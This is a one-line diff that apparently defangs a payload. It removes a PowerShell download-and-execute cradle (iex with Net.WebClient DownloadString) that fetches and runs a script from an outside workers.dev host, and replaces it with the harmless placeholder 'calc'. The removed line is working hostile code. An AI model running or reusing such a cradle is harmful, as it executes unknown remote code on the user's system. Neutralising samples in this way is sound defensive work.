@@ -1,1 +1,1 @@
-iex((New-Object Net.WebClient).DownloadString('https://chk.leorikriot.workers.dev/updater.txt'))
+calc
